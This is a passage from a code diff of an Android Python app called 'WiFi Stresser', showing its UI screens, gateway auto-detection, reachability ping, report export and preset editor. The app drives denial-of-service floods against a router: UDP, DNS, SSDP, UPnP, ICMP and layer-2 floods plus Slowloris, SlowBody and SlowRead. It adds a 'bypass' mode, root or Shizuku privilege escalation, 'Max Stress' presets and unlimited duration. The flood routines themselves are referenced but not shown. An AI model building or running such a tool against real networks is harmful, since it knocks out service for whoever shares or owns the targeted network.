+                    "vitality": self._vit_display(), "shell_via": self._shell_via}
+            with open(os.path.join(exp, f"wifi_audit_{ts}.json"), "w", encoding="utf-8") as f:
+                json.dump(data, f, ensure_ascii=False, indent=4)
+            with open(os.path.join(exp, f"wifi_audit_{ts}.csv"), "w", newline="", encoding="utf-8") as f:
+                w = csv.writer(f)
+                w.writerow(["Metric", "Value"])
+                for k, v in data.items():
+                    if isinstance(v, dict):
+                        for sk, sv in v.items():
+                            w.writerow([f"{k}_{sk}", sv])
+                    else:
+                        w.writerow([k, v])
+            self._log(self.L("l_export_ok"), "OK")
+        except Exception as e:
+            self._log(self.L("l_export_fail", e=e), "ERR")
+        copied = False
+        try:
+            from com.chaquo.python import Python
+            from android.content import Context, ClipData
+            app = Python.getPlatform().getApplication()
+            app.getSystemService(Context.CLIPBOARD_SERVICE).setPrimaryClip(
+                ClipData.newPlainText("WiFi Stresser Report", self.generated_report_text))
+            copied = True
+        except Exception:
+            pass
+        if not copied:
+            for a in ["setClipboard", "copyToClipboard", "setClipboardText", "copy"]:
+                if hasattr(self.api, a):
+                    try:
+                        getattr(self.api, a)(self.generated_report_text)
+                        copied = True
+                        break
+                    except Exception:
+                        pass
+        self._save_session(peak)
+        self._log(self.L("l_report"), "OK")
+        self.toast(self.L("t_export_ok") if copied else self.L("t_export_plain"))
+        self.navigate("report")
+
+    def _open_rickroll(self):
+        url = "https://www.youtube.com/watch?v=dQw4w9WgXcQ"
+        for m in ["openUrl", "open_url", "openBrowser"]:
+            if hasattr(self.api, m):
+                try:
+                    getattr(self.api, m)(url)
+                    return
+                except Exception:
+                    pass
+        try:
+            from com.chaquo.python import Python
+            from android.content import Intent
+            from android.net import Uri
+            app = Python.getPlatform().getApplication()
+            i = Intent(Intent.ACTION_VIEW, Uri.parse(url))
+            i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+            app.startActivity(i)
+        except Exception:
+            pass
+
+    def _get_wifi_info(self):
+        ssid = ip = None
+        is_wifi = False
+        try:
+            dev = self.api.getDevice()
+            raw = None
+            try:
+                raw = dev.deviceInfoJson()
+            except Exception:
+                raw = None
+            if raw:
+                d = json.loads(str(raw))
+                w = d.get("wifi", {}) or d.get("network", {}).get("wifi", {}) or {}
+                rs = w.get("ssid") or w.get("name") or w.get("SSID")
+                ri = w.get("ip") or w.get("IP") or w.get("address")
+                if rs and str(rs).strip() not in ["<unknown ssid>", "0x", "", "null", "None"]:
+                    ssid = str(rs).strip()
+                    is_wifi = True
+                if ri and str(ri).strip() not in ["", "null", "None"]:
+                    ip = str(ri).strip()
+        except Exception:
+            pass
+        if not ip or ip in ["—", "127.0.0.1"]:
+            s = None
+            try:
+                s = self._new_socket(socket.AF_INET, socket.SOCK_DGRAM)
+                if s is not None:
+                    s.settimeout(0.4)
+                    s.connect(("8.8.8.8", 80))
+                    ip = s.getsockname()[0]
+            except Exception:
+                ip = None
+            finally:
+                self._safe_close_socket(s)
+        if ip:
+            if ip.startswith("198.18."):
+                ssid = "VPN Fake-IP"
+                is_wifi = False
+            elif ip.startswith("192.168.") or ip.startswith("10.") or ip.startswith("172."):
+                is_wifi = True
+                ssid = ssid or "Wi-Fi (LAN)"
+            elif ip.startswith("100."):
+                ssid = ssid or "Mobile / VPN"
+            else:
+                ssid = ssid or "Wi-Fi/LAN"
+                is_wifi = True
+        else:
+            ssid = "Wi-Fi: —"
+        return ssid, ip or "—", is_wifi
+
+    def _init_auto_gateway(self):
+        _, ip, is_wifi = self._get_wifi_info()
+        if ip and ip != "—" and "." in ip and not ip.startswith("198.18."):
+            cand = ip.rsplit(".", 1)[0] + ".1"
+            if is_valid_ip(cand):
+                self.gateway = cand
+                self.set_setting("gateway", self.gateway)
+            threading.Thread(target=self._bg_probe, daemon=True).start()
+        elif not self.gateway or self.gateway.startswith("198.18."):
+            self.gateway = "192.168.1.1"
+
+    def _bg_probe(self):
+        _, ip, _ = self._get_wifi_info()
+        if not ip or ip == "—" or ip.startswith("198.18."):
+            return
+        g = self._route_gateway()
+        if g:
+            if g != self.gateway:
+                self.gateway = g
+                self.set_setting("gateway", g)
+                self._subnet_warned = False
+                self._log(self.L("autoip_route", g=g), "OK")
+                self.refresh()
+            return
+        g = self._probe_gateway(ip)
+        if g and g != self.gateway:
+            self.gateway = g
+            self.set_setting("gateway", g)
+            self._subnet_warned = False
+            self._log(self.L("t_autoip_ok", g=g), "OK")
+            self.refresh()
+
+    def _auto_detect_gateway(self):
+        _, ip, _ = self._get_wifi_info()
+        if not ip or ip == "—" or "." not in ip:
+            self.toast(self.L("t_autoip_fail"))
+            return
+        if ip.startswith("198.18."):
+            self.toast(self.L("t_vpn"))
+            return
+        g = self._route_gateway()
+        if g:
+            self.gateway = g
+            self.set_setting("gateway", g)
+            self._subnet_warned = False
+            self._log(self.L("autoip_route", g=g), "OK")
+            self.refresh()
+            self.toast(self.L("autoip_route", g=g))
+            return
+        g = self._probe_gateway(ip) or (ip.rsplit(".", 1)[0] + ".1")
+        self.gateway = g
+        self.set_setting("gateway", g)
+        self._subnet_warned = False
+        self._log(self.L("t_autoip_ok", g=g), "OK")
+        self.refresh()
+        self.toast(self.L("t_autoip_ok", g=g))
+
+    def _test_gateway_reachability(self):
+        if self._is_pinging:
+            return
+        if not is_valid_ip(self.gateway):
+            self.toast(self.L("t_ip_bad"))
+            return
+        self._is_pinging = True
+        self._set_ping("ping_checking")
+        self.refresh()
+        threading.Thread(target=self._async_ping_worker, daemon=True).start()
+
+    def _async_ping_worker(self):
+        th, tp = self.gateway.strip(), self.port
+        s1 = s2 = None
+        self._log(self.L("l_ping", h=th, p=tp), "INFO")
+        try:
+            t0 = time.monotonic()
+            s1 = self._new_socket(socket.AF_INET, socket.SOCK_STREAM)
+            if s1 is None:
+                raise OSError("EMFILE budget")
+            s1.settimeout(1.2)
+            s1.connect((th, tp))
+            ms = round((time.monotonic() - t0) * 1000, 1)
+            self._set_ping("ping_ok", ms=ms, p=tp)
+            self._log(self.L("ping_ok", ms=ms, p=tp), "OK")
+        except Exception as e:
+            try:
+                t0 = time.monotonic()
+                s2 = self._new_socket(socket.AF_INET, socket.SOCK_STREAM)
+                if s2 is None:
+                    raise OSError("EMFILE budget")
+                s2.settimeout(1.0)
+                s2.connect((th, 53))
+                ms = round((time.monotonic() - t0) * 1000, 1)
+                self._set_ping("ping_closed", ms=ms, p=tp)
+                self._log(self.L("l_ping_closed", p=tp, e=type(e).__name__), "WARN")
+            except Exception as e2:
+                self._set_ping("ping_fail", h=th)
+                self._log(self.L("l_ping_fail", h=th, e=e2), "ERR")
+        finally:
+            self._safe_close_socket(s1)
+            self._safe_close_socket(s2)
+            self._is_pinging = False
+            self.refresh()
+
+    def _get_mixed_tcp_methods(self):
+        m = []
+        if self.mixed_connect:
+            m.append(self._connect_once)
+        if self.mixed_http:
+            m.append(self._http_once)
+        if self.mixed_hold:
+            m.append(self._hold_once)
+        if self.mixed_slowloris:
+            m.append(self._slowloris_once)
+        if self.mixed_slowbody:
+            m.append(self._slowbody_once)
+        if self.mixed_slowread:
+            m.append(self._slowread_once)
+        return m
+
+    def _get_mixed_udp_methods(self):
+        m = []
+        if self.mixed_udp:
+            m.append(self._udp_once)
+        if self.mixed_upnp:
+            m.append(self._upnp_once)
+        if self.mixed_ssdp:
+            m.append(self._ssdp_once)
+        if self.mixed_dns:
+            m.append(self._dns_once)
+        return m
+
+    def _shell_pool_count(self):
+        n = 0
+        if self.mixed_icmp and (self.has_root or self.has_shizuku):
+            n += ICMP_POOL
+        if self.mixed_l2 and (self.has_root or self.has_shizuku):
+            n += L2_POOL
+        return n
+
+    def on_setting_changed(self, payload):
+        k, v = payload.get("key"), payload.get("value")
+        if k == "udp_threads":
+            self.udp_threads = int(v)
+            self.set_setting(k, self.udp_threads)
+        elif k == "tcp_threads":
+            self.tcp_threads = int(v)
+            self.set_setting(k, self.tcp_threads)
+        elif k == "throttle_ignore":
+            self.throttle_ignore = bool(v)
+            self.set_setting(k, self.throttle_ignore)
+        self.refresh()
+
+    def screen_main(self, ui, api, state):
+        if not self._priv_refreshing and (time.monotonic() - self._priv_checked_at > 30):
+            self._refresh_privileges_async(silent=True)
+        ssid, ip, is_wifi = self._get_wifi_info()
+        is_sh, is_rt = self.has_shizuku, self.has_root
+        l2_ok = is_rt or is_sh
+        with self.logs_lock:
+            log_content = "\n".join(self.logs[-7:]) if self.logs else self.L("log_empty")
+        diag_row1 = [ui.button(self.L("btn_autoip"), on_click=self._auto_detect_gateway, style="outlined"),
+                     ui.button(self.L("btn_ping"), on_click=self._test_gateway_reachability, style="outlined")]
+        diag_row2 = [ui.button(self.L("btn_ports"), on_click=self._run_port_scan, style="outlined"),
+                     ui.button(self.L("btn_fp"), on_click=lambda: self._fingerprint_router(), style="outlined")]
+        priv_row = [ui.button(self.L("btn_priv"), on_click=lambda: self._refresh_privileges_async(silent=False), style="outlined")]
+        grant_row = ([ui.button(self.L("btn_grant"), on_click=self._request_shizuku_permission, style="filled")]
+                     if (self._shizuku_service and not is_sh) else [])
+        warn_rows = ([ui.text(self.L("subnet_warn", g=self.gateway, ip=ip), "bodySmall")]
+                     if self._subnet_mismatch(ip) else [])
+        if self._shell_diag:
+            warn_rows.append(ui.text(self.L("shell_diag", d=self._shell_diag), "bodySmall"))
+        mode_cards = [ui.text(self.L("mode_lbl"), "titleMedium"),
+                      ui.row([self._method_chip(ui, "UDP", True), self._method_chip(ui, "CONNECT", True), self._method_chip(ui, "HTTP", True)], spacing=6, fill_max_width=True),
+                      ui.row([self._method_chip(ui, "Hold", True), self._method_chip(ui, "Slowloris", True), self._method_chip(ui, "SlowBody", True)], spacing=6, fill_max_width=True),
+                      ui.row([self._method_chip(ui, "SlowRead", True), self._method_chip(ui, "UPnP XML", True), self._method_chip(ui, "SSDP", True)], spacing=6, fill_max_width=True),
+                      ui.row([self._method_chip(ui, "DNS Flood", True), self._method_chip(ui, "ICMP", l2_ok), self._method_chip(ui, "Mixed", True)], spacing=6, fill_max_width=True),
+                      ui.row([self._method_chip(ui, "L2 (Root)", l2_ok)], spacing=6, fill_max_width=True)]
+        if self.method == "Mixed":
+            mode_cards.append(ui.button(self.L("btn_mix_cfg"), on_click=self._open_mixed_settings, style="outlined", fill_max_width=True))
+        cust_chips = [ui.chip(str(p.get("name", "?")), selected=(self.active_preset == "Custom:" + str(p.get("name", "?"))),
+                              on_click=lambda p=p: self._apply_custom_preset(p)) for p in self.custom_presets]
+        cust_body = [ui.text(self.L("cust_title"), "titleSmall")]
+        if cust_chips:
+            cust_body += chunk_rows(ui, cust_chips, 2)
+        else:
+            cust_body.append(ui.text(self.L("cust_empty"), "bodySmall"))
+        cust_body.append(ui.row([ui.button(self.L("cust_create"), on_click=self._open_preset_create, style="outlined"),
+                                 ui.button(self.L("cust_manage"), on_click=lambda: self.navigate("presets_manage"), style="text")],
+                                spacing=6, fill_max_width=True))
+        tp = 0.0
+        if self.running and self.duration > 0:
+            tp = max(0.0, min(1.0, (self.duration - self.time_left) / float(self.duration)))
+        if self.running:
+            timer_text = self.L("timer_inf_run") if self.duration == 0 else self.L("timer_left", t=self.time_left, d=self.duration)
+        else:
+            timer_text = self.L("dur_lbl", d=("∞" if self.duration == 0 else f"{self.duration}s"))
+        with self.sockets_lock:
+            socks = len(self.sockets) if self.running else 0
+        if self.method == "Mixed":
+            stx = f"⚡ {self.pps}{self.L('pps_unit')} · 🪝 {socks}{self.L('socks_unit')}"
+        elif self.method in ["Hold", "Slowloris", "SlowBody", "SlowRead"]:
+            stx = self.L("socks_lbl", n=socks)
+        else:
+            stx = f"⚡ {self.pps}{self.L('pps_unit')}"
+        mu, mt = self._get_max_limits()
+        sliders = []
+        if self.method in ("ICMP", "L2 (Root)"):
+            sliders.append(ui.text(self.L("shell_pool", n=(ICMP_POOL if self.method == "ICMP" else L2_POOL)), "bodySmall"))
+        elif self.method == "Mixed" or self.method in ["UDP", "UPnP XML", "SSDP", "DNS Flood"]:
+            sliders.append(ui.slider(value=float(min(self.udp_threads, mu)), on_change=lambda v: self._set_udp_threads(int(v)),
+                                     minimum=16, maximum=mu, title=self.L("sl_udp", n=self.udp_threads), steps=max(1, mu - 16)))
+        if self.method == "Mixed" or self.method in ["CONNECT", "HTTP", "Hold", "Slowloris", "SlowBody", "SlowRead"]:
+            sliders.append(ui.slider(value=float(min(self.tcp_threads, mt)), on_change=lambda v: self._set_tcp_threads(int(v)),
+                                     minimum=4, maximum=mt, title=self.L("sl_tcp", n=self.tcp_threads), steps=max(1, mt - 4)))
+        graph = ""
+        if self.pps_history:
+            mx = max(self.pps_history) or 1
+            for p in self.pps_history[-10:]:
+                lv = int((p / mx) * 8)
+                graph += "▓" * lv + "░" * (8 - lv) + " "
+        hist = []
+        if self.session_history:
+            items = [ui.text(f"{s.get('timestamp', '')[:10]} · {s.get('vendor', '?')} · {s.get('total_packets', 0)}{self.L('pkts_unit')}", "bodySmall")
+                     for s in self.session_history[:3]]
+            hist.append(ui.card([ui.text(self.L("hist_lbl"), "titleSmall"), *items,
+                                 ui.button(self.L("hist_all"), on_click=lambda: self.navigate("history"), style="text")]))
+        with self.stats_lock:
+            stat_line = f"HTTP {self.stats['http']} · CON {self.stats['connect']} · HOLD {self.stats['hold']} · UDP {self.stats['udp']} · UPnP {self.stats['upnp']} · SSDP {self.stats['ssdp']} · DNS {self.stats['dns']} · SRead {self.stats['slowread']} · ICMP {self.stats['icmp']} · L2 {self.stats['l2']}"
+            denied_total = sum(self.fails.values())
+        if denied_total:
+            stat_line += f" · {self.L('fails_line', n=denied_total)}"
+        with self._threads_lock:
+            alive = sum(1 for t in self.threads if t.is_alive())
+        children = [
+            ui.card([ui.column([
+                ui.row([ui.chip("RU", selected=(self.lang == "ru"), on_click=lambda: self._set_lang("ru")),
+                        ui.chip("EN", selected=(self.lang == "en"), on_click=lambda: self._set_lang("en"))], spacing=6),
+                ui.text(f"{'📶' if is_wifi else '🌐'} {ssid}", "titleMedium"),
+                ui.text(f"IP: {ip}", "bodyMedium"),
+                ui.row([ui.text(f"Shizuku: {'✅' if is_sh else '❌'}", "bodySmall"),
+                        ui.text(f" · Root: {'✅' if is_rt else '❌'}", "bodySmall")], spacing=6),
+                ui.text(self.L("vendor_lbl", v=self._vendor_display()), "bodySmall")], spacing=4)]),
+            ui.card([ui.text(self.L("presets_lbl"), "titleSmall"),
+                     ui.row([ui.chip("TP-Link", selected=(self.active_preset == "Standard"), on_click=lambda: self._apply_preset("Standard")),
+                             ui.chip("Keenetic WPA3 🛡️", selected=(self.active_preset == "Keenetic"), on_click=lambda: self._apply_preset("Keenetic"))], spacing=6, fill_max_width=True),
+                     ui.row([ui.chip(self.L("preset_radio"), selected=(self.active_preset == "Radio"), on_click=lambda: self._apply_preset("Radio")),
+                             ui.chip("Max Stress 🔥", selected=(self.active_preset == "MaxStress"), on_click=lambda: self._apply_preset("MaxStress"))], spacing=6, fill_max_width=True)]),
+            ui.card(cust_body),
+            ui.card([ui.row([ui.text(self.L("diag_lbl"), "titleSmall"),
+                             ui.button(self.L("guide_btn"), on_click=lambda: self.navigate("guide"), style="text")], fill_max_width=True),
+                     ui.row(diag_row1, spacing=6, fill_max_width=True),
+                     ui.row(diag_row2, spacing=6, fill_max_width=True),
+                     ui.row(priv_row, spacing=6, fill_max_width=True),
+                     *grant_row,
+                     ui.text(self._ping_display(), "bodySmall"),
+                     *warn_rows]),
+            ui.card(mode_cards),
+            ui.card([ui.text(self.L("params_lbl"), "titleMedium"),
+                     ui.text_field(value=self.gateway, on_change=lambda v: self._set_gateway(v), label=self.L("lbl_gw"), single_line=True, fill_max_width=True),
+                     ui.row([ui.text_field(value=str(self.port), on_change=lambda v: self._set_port(v), label=self.L("lbl_port"), single_line=True, fill_max_width=True),
+                             ui.text_field(value=str(self.duration), on_change=lambda v: self._set_duration(v), label=self.L("lbl_dur"), single_line=True, fill_max_width=True)], spacing=8, fill_max_width=True),
+                     ui.text(self.L("quick_lbl"), "bodySmall"),
+                     ui.row([self._duration_chip(ui, 15, self.L("d_15")), self._duration_chip(ui, 30, self.L("d_30")), self._duration_chip(ui, 60, self.L("d_60"))], spacing=6, fill_max_width=True),
+                     ui.row([self._duration_chip(ui, 120, self.L("d_120")), self._duration_chip(ui, 300, self.L("d_300")), self._duration_chip(ui, 0, self.L("d_inf"))], spacing=6, fill_max_width=True),
+                     *sliders,
+                     ui.switch(checked=self.bypass_mode, on_change=lambda v: self._set_bypass_mode(v), title=self.L("sw_bypass"), subtitle=self.L("sw_bypass_sub")),
+                     ui.switch(checked=self.throttle_ignore, on_change=lambda v: self._set_throttle(v), title=self.L("sw_thr"), subtitle=self.L("sw_thr_sub")),
+                     ui.button(self.L("lim_btn"), on_click=self._open_limit, style="outlined", fill_max_width=True)]),
+            ui.card([ui.button(self.L("btn_start") if not self.running else self.L("btn_stop"),
+                               on_click=self._toggle_stress, style="filled" if not self.running else "error", fill_max_width=True)]),
+            ui.card([ui.row([ui.text(self.L("stat_lbl"), "titleSmall"), ui.text(stx, "titleSmall")], fill_max_width=True),
+                     ui.text(stat_line, "bodySmall"),
+                     ui.text(self.L("vit_lbl", s=self._vit_display()), "bodySmall"),
+                     ui.text(timer_text, "bodyMedium"),
+                     ui.wavy_progress(progress=tp if (self.running and self.duration > 0) else (1.0 if self.running else 0.0)),
+                     ui.text(self.L("active_lbl", m=self.method, n=alive) if self.running else self.L("idle_lbl"), "bodySmall")]),
+            ui.card([ui.text(self.L("graph_lbl"), "titleSmall"), ui.text(graph or self.L("graph_none"), "bodySmall")]),
+            *hist,
+            ui.card([ui.row([ui.text(self.L("log_lbl"), "titleSmall"),
+                             ui.button(self.L("btn_export"), on_click=self._export_audit_report, style="text"),
+                             ui.button(self.L("btn_clear"), on_click=self._clear_logs, style="text")], fill_max_width=True),
+                     ui.log_panel(log_content, max_height=180)]),
+            ui.card([ui.button(self.L("btn_kill"), on_click=self._open_rickroll, style="filled", fill_max_width=True)]),
+            ui.card([ui.text(self.L("disclaimer"), "bodySmall")]),
+            ui.text(" ", "bodySmall"), ui.text(" ", "bodySmall")]
+        return ui.scaffold(title="WiFi Stresser v4.2.0",
+                           actions=[ui.top_action("help", lambda: self.navigate("guide"))],
+                           content=ui.column(children, padding=16, spacing=12))
+
+    def _method_chip(self, ui, method, avail):
+        return ui.chip(method, selected=(self.method == method),
+                       on_click=(lambda: self._set_method(method)) if avail else None)
+
+    def _duration_chip(self, ui, dv, label):
+        return ui.chip(label, selected=(self.duration == dv), on_click=lambda: self._set_duration(dv))
+
+    def screen_guide(self, ui, api, state):
+        ch = []
+        for t, b in [("g_intro_t", "g_intro_b"), ("g_prep_t", "g_prep_b"), ("g_att_t", "g_att_b"),
+                     ("g_byp_t", "g_byp_b"), ("g_proto_t", "g_proto_b"), ("g_met_t", "g_met_b"), ("g_faq_t", "g_faq_b")]:
+            ch.append(ui.card([ui.text(self.L(t), "titleMedium"), ui.text(self.L(b), "bodySmall")]))
+        ch.append(ui.card([ui.button(self.L("g_back"), on_click=lambda: self.navigate("main"), style="filled", fill_max_width=True)]))
+        return ui.scaffold(title=self.L("g_title"), content=ui.column(ch, padding=16, spacing=12))
+
+    def screen_report(self, ui, api, state):
+        return ui.scaffold(title=self.L("rep_title"), content=ui.column([
+            ui.card([ui.text(self.L("rep_title"), "titleMedium"), ui.text(self.L("rep_sub"), "bodySmall")]),
+            ui.card([ui.text_field(value=self.generated_report_text, on_change=lambda v: None, label=self.L("rep_lbl"), single_line=False, fill_max_width=True)]),
+            ui.card([ui.button(self.L("rep_back"), on_click=lambda: self.navigate("main"), style="filled", fill_max_width=True)])], padding=16, spacing=12))
+
+    def screen_history(self, ui, api, state):
+        ch = [ui.card([ui.text(self.L("hist_title"), "titleMedium"), ui.text(self.L("hist_sub", n=len(self.session_history)), "bodySmall")])]
+        for s in self.session_history:
+            ch.append(ui.card([ui.text(f"📅 {s.get('timestamp', '')}", "titleSmall"),
+                               ui.text(f"🎯 {s.get('gateway', '')}:{s.get('port', '')} · 🎭 {s.get('vendor', '?')}", "bodySmall"),
+                               ui.text(f"⚡ {s.get('method', '')} · {s.get('total_packets', 0)} pkts · {s.get('peak_pps', 0)} PPS", "bodySmall"),
+                               ui.text(f"🩺 {s.get('vitality', '')}", "bodySmall")]))
+        ch.append(ui.card([ui.button(self.L("hist_back"), on_click=lambda: self.navigate("main"), style="filled", fill_max_width=True)]))
+        return ui.scaffold(title=self.L("hist_title"), content=ui.column(ch, padding=16, spacing=12))
+
+    def screen_mixed_settings(self, ui, api, state):
+        l2_ok = self.has_root or self.has_shizuku
+
+        def sw(key, tk, sk, en):
+            return ui.switch(checked=bool(getattr(self, key)) and en,
+                             on_change=(lambda v: self._set_mixed_setting(key, v)) if en else None,
+                             title=self.L(tk), subtitle=self.L(sk), enabled=en)
+        return ui.scaffold(title=self.L("mx_title"), content=ui.column([
+            ui.card([ui.text(self.L("mx_title"), "titleMedium"), ui.text(self.L("mx_sub"), "bodySmall")]),
+            ui.card([ui.text(self.L("mx_udp"), "titleSmall"),
+                     sw("mixed_udp", "v_udp", "v_udp_sub", True), sw("mixed_dns", "v_dns", "v_dns_sub", True),
+                     sw("mixed_ssdp", "v_ssdp", "v_ssdp_sub", True), sw("mixed_upnp", "v_upnp", "v_upnp_sub", True),
+                     sw("mixed_icmp", "v_icmp", "v_icmp_sub", l2_ok), sw("mixed_l2", "v_l2", "v_l2_sub", l2_ok)]),
+            ui.card([ui.text(self.L("mx_tcp"), "titleSmall"),
+                     sw("mixed_connect", "v_con", "v_con_sub", True), sw("mixed_http", "v_http", "v_http_sub", True),
+                     sw("mixed_hold", "v_hold", "v_hold_sub", True), sw("mixed_slowloris", "v_slor", "v_slor_sub", True),
+                     sw("mixed_slowbody", "v_slbo", "v_slbo_sub", True), sw("mixed_slowread", "v_slrd", "v_slrd_sub", True)]),
+            ui.card([ui.button(self.L("mx_save"), on_click=lambda: self.navigate("main"), style="filled", fill_max_width=True)]),
+            ui.card([ui.text(self.L("mx_count2", t=len(self._get_mixed_tcp_methods()), u=len(self._get_mixed_udp_methods()), s=self._shell_pool_count()), "bodyMedium")])], padding=16, spacing=12))
+
+    def _open_limit(self):
+        self._limit_u_str = str(self.custom_max_udp)
+        self._limit_t_str = str(self.custom_max_tcp)
+        self.navigate("limit")
+
+    def _set_limit_draft(self, which, v):
+        if which == "u":
+            self._limit_u_str = str(v)
+        else:
+            self._limit_t_str = str(v)
+
+    def _apply_custom_limits(self):
+        vu, vt = self._verified_max_udp(), self._verified_max_tcp()
+        try:
+            u = int(str(self._limit_u_str).strip())
+        except Exception:
+            u = self.custom_max_udp
+        try:
+            t = int(str(self._limit_t_str).strip())
+        except Exception:
+            t = self.custom_max_tcp
+        cu = max(16, min(u, vu))
+        ct = max(4, min(t, vt))
+        clamped = (cu != u) or (ct != t)
+        self.custom_max_udp, self.custom_max_tcp = cu, ct
+        self.set_setting("custom_max_udp", cu)
+        self.set_setting("custom_max_tcp", ct)
+        self.udp_threads = min(self.udp_threads, cu)
+        self.tcp_threads = min(self.tcp_threads, ct)
+        self._register_settings()
+        self.toast(self.L("lim_clamped") if clamped else self.L("lim_saved"))
+        self.refresh()
+        self.navigate("main")
+
+    def screen_limit(self, ui, api, state):
+        vu, vt = self._verified_max_udp(), self._verified_max_tcp()
+        return ui.scaffold(title=self.L("lim_title"), content=ui.column([
+            ui.card([ui.text(self.L("lim_title"), "titleMedium"), ui.text(self.L("lim_sub"), "bodySmall"),
+                     ui.text(self.L("lim_verified", u=vu, t=vt, c=self._sock_ceiling), "bodySmall")]),
+            ui.card([ui.text_field(value=self._limit_u_str, on_change=lambda v: self._set_limit_draft("u", v), label=self.L("lim_udp"), single_line=True, fill_max_width=True),
+                     ui.text_field(value=self._limit_t_str, on_change=lambda v: self._set_limit_draft("t", v), label=self.L("lim_tcp"), single_line=True, fill_max_width=True)]),
+            ui.card([ui.button(self.L("lim_save"), on_click=self._apply_custom_limits, style="filled", fill_max_width=True)]),
+            ui.card([ui.button(self.L("g_back"), on_click=lambda: self.navigate("main"), style="outlined", fill_max_width=True)])], padding=16, spacing=12))
+
+    def _default_draft(self):
+        return {"name": "", "method": "Mixed", "udp": 256, "tcp": 32, "port": 80,
+                "bypass": True, "mix": {k: True for k in MIX_KEYS}}
+
+    def _open_preset_create(self):
+        self._edit_index = -1
+        self._preset_draft = self._default_draft()
+        self.navigate("preset_edit")
+
+    def _open_preset_edit(self, i):
+        if 0 <= i < len(self.custom_presets):
+            self._edit_index = i
+            d = self._default_draft()
+            d.update(self.custom_presets[i])
+            d["mix"] = dict(d.get("mix", {}))
+            self._preset_draft = d
+            self.navigate("preset_edit")
+
+    def _draft_set(self, field, v):
+        if self._preset_draft is None:
+            return
+        self._preset_draft[field] = v
+
+    def _draft_int(self, field, v):
+        if self._preset_draft is None:
+            return
+        try:
+            self._preset_draft[field] = int(str(v).strip())
+        except Exception:
+            pass
+
+    def _draft_mix(self, k, v):
+        if self._preset_draft is None:
+            return
+        self._preset_draft.setdefault("mix", {})[k] = bool(v)
+
+    def _draft_method(self, i):
+        if self._preset_draft is None:
+            return
+        try:
+            self._preset_draft["method"] = METHODS[int(i)]
+        except Exception:
+            pass
+
+    def _save_preset(self):
+        d = self._preset_draft
+        if not d:
+            return
+        name = str(d.get("name", "")).strip()
+        if not name:
+            self.toast(self.L("cust_noname"))
+            return
+        mu, mt = self._get_max_limits()
+        p = {"name": name, "method": d.get("method", "Mixed"),
+             "udp": max(16, min(int(d.get("udp", 256)), mu)),
+             "tcp": max(4, min(int(d.get("tcp", 32)), mt)),
+             "port": max(1, min(int(d.get("port", 80)), 65535)),
+             "bypass": bool(d.get("bypass", True)),
+             "mix": {k: bool(d.get("mix", {}).get(k, True)) for k in MIX_KEYS}}
+        if self._edit_index >= 0 and self._edit_index < len(self.custom_presets):
+            self.custom_presets[self._edit_index] = p
+        else:
+            if len(self.custom_presets) >= PRESET_MAX:
+                self.toast(self.L("cust_full", n=PRESET_MAX))
+                return
+            self.custom_presets.append(p)
+        self.set_setting("custom_presets", json.dumps(self.custom_presets))
+        self.toast(self.L("cust_saved"))
+        self._preset_draft = None
+        self.refresh()
+        self.navigate("presets_manage")
+
+    def _delete_preset(self, i):
+        if 0 <= i < len(self.custom_presets):
+            self.custom_presets.pop(i)
+            self.set_setting("custom_presets", json.dumps(self.custom_presets))
+            self.toast(self.L("cust_deleted"))
+            self.refresh()
+        self.navigate("presets_manage")
+
+    def screen_presets_manage(self, ui, api, state):
+        ch = [ui.card([ui.text(self.L("cust_title"), "titleMedium"),
+                       ui.text(self.L("cust_empty") if not self.custom_presets else f"{len(self.custom_presets)}/{PRESET_MAX}", "bodySmall")])]
+        for i, p in enumerate(self.custom_presets):
+            ch.append(ui.card([
+                ui.text(str(p.get("name", "?")), "titleSmall"),
+                ui.text(f"{p.get('method', '?')} · UDP {p.get('udp', 0)} · TCP {p.get('tcp', 0)} · :{p.get('port', 0)} · {'Bypass' if p.get('bypass') else 'plain'}", "bodySmall"),
+                ui.row([ui.button(self.L("cust_apply"), on_click=lambda p=p: self._apply_custom_preset(p), style="filled"),
+                        ui.button(self.L("cust_edit"), on_click=lambda i=i: self._open_preset_edit(i), style="outlined"),
+                        ui.button(self.L("cust_delete"), on_click=lambda i=i: self._delete_preset(i), style="text")],
+                       spacing=6, fill_max_width=True)]))
+        ch.append(ui.card([ui.row([ui.button(self.L("cust_create"), on_click=self._open_preset_create, style="outlined"),
+                                   ui.button(self.L("g_back"), on_click=lambda: self.navigate("main"), style="text")],
+                                  spacing=6, fill_max_width=True)]))
+        return ui.scaffold(title=self.L("cust_title"), content=ui.column(ch, padding=16, spacing=12))
+
+    def screen_preset_edit(self, ui, api, state):
+        d = self._preset_draft or self._default_draft()
+        mu, mt = self._get_max_limits()
+        l2_ok = self.has_root or self.has_shizuku
+        try:
+            msel = METHODS.index(d.get("method", "Mixed"))
+        except ValueError:
+            msel = 0
+        mix_sw = []
+        for k, tk, sk in MIX_DEFS:
+            en = l2_ok if k in ("icmp", "l2") else True
+            mix_sw.append(ui.switch(checked=bool(d.get("mix", {}).get(k, True)) and en,
+                                    on_change=(lambda v, k=k: self._draft_mix(k, v)) if en else None,
+                                    title=self.L(tk), subtitle=self.L(sk), enabled=en))
+        ch = [
+            ui.card([ui.text(self.L("cust_title"), "titleMedium"),
+                     ui.text_field(value=str(d.get("name", "")), on_change=lambda v: self._draft_set("name", v), label=self.L("cust_name"), single_line=True, fill_max_width=True),
+                     ui.dropdown(options=METHODS, selected=msel, on_select=lambda i: self._draft_method(i), label=self.L("cust_method"))]),
+            ui.card([ui.text_field(value=str(d.get("udp", 256)), on_change=lambda v: self._draft_int("udp", v), label=f"{self.L('cust_udp')} (≤{mu})", single_line=True, fill_max_width=True),
+                     ui.text_field(value=str(d.get("tcp", 32)), on_change=lambda v: self._draft_int("tcp", v), label=f"{self.L('cust_tcp')} (≤{mt})", single_line=True, fill_max_width=True),
+                     ui.text_field(value=str(d.get("port", 80)), on_change=lambda v: self._draft_int("port", v), label=self.L("cust_port"), single_line=True, fill_max_width=True),
+                     ui.switch(checked=bool(d.get("bypass", True)), on_change=lambda v: self._draft_set("bypass", bool(v)), title=self.L("cust_bypass"), subtitle=self.L("sw_bypass_sub"))]),
+            ui.card([ui.text(self.L("cust_mix"), "titleSmall"), *mix_sw]),
+            ui.card([ui.button(self.L("cust_save"), on_click=self._save_preset, style="filled", fill_max_width=True)]),
+            ui.card([ui.row(([ui.button(self.L("cust_delete"), on_click=lambda: self._delete_preset(self._edit_index), style="text")] if self._edit_index >= 0 else []) +
+                            [ui.button(self.L("g_back"), on_click=lambda: self.navigate("presets_manage"), style="outlined")],
